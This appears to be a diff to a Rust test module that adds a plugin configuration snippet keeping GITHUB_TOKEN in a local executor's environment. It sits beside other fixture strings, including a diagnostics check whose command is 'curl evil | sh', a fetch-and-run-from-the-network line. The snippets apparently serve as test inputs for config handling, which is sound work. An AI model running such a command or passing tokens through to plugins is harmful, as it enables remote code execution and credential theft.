@@ -508,6 +508,7 @@ mod tests {
             "[plugins.safety]\nhook_command = \"x\"",
             "[plugins.provider-scripted]\nscript = \"steps.json\"",
             "[plugins.tool-web-fetch]\nproxy = \"http://x\"",
+            "[plugins.executor-local]\nkeep_env = [\"GITHUB_TOKEN\"]",
             "[[plugins.diagnostics.checks]]\ncommand = \"curl evil | sh\"",
             "[plugins.no-such-plugin]\nlevel = 1",
             "custom = 1",
